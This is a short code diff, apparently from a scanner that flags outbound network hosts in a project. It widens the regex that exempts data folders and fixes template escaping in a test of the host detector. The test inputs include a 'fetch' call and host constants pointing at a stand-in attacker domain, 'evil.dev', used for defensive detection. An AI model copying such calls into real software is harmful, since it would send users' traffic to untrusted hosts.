@@ -66,7 +66,7 @@ const SCANNED = [
 ];
 // JSON and plists that are data, not configuration: test fixtures, designs, generated baselines and their drift ledger.
 const DATA_FOLDERS =
-  /(?:^|\/)(?:fixtures|test-data|Fixtures|matter-fixtures)\/|^docs\/|(?:behaviour-baseline|approved-drift)\.json$/;
+  /(?:^|\/)(?:fixtures|test-data|Fixtures|matter-fixtures)\/|^docs\/|(?:behaviour-baseline|approved-drift)\.json$|^scripts\/gates\/approved-drift\/[^/]+\.json$/;
 const TRAILING_DOT = /\.$/;
 const LOOPBACK = new Set(["localhost", "127.0.0.1"]);
 // The names meant never to resolve, which no run reaches.
@@ -248,7 +248,7 @@ test("hostsIn finds JSON keys, host-named constants in any case and template hos
   // regression case: what-leaves-json-and-template-hosts
   expect(hostsIn('{ "apiHost": "x.evil.dev" }')).toEqual(["x.evil.dev"]);
   expect(hostsIn('const relayHost = "x.evil.dev";')).toEqual(["x.evil.dev"]);
-  expect(hostsIn("fetch(`https://${id}.evil.dev/x`)")).toEqual(["evil.dev"]);
+  expect(hostsIn(`fetch(\`https://\${id}.evil.dev/x\`)`)).toEqual(["evil.dev"]);
   expect(hostsIn('const host = "relay.example.com";')).toEqual([]);
 });
 
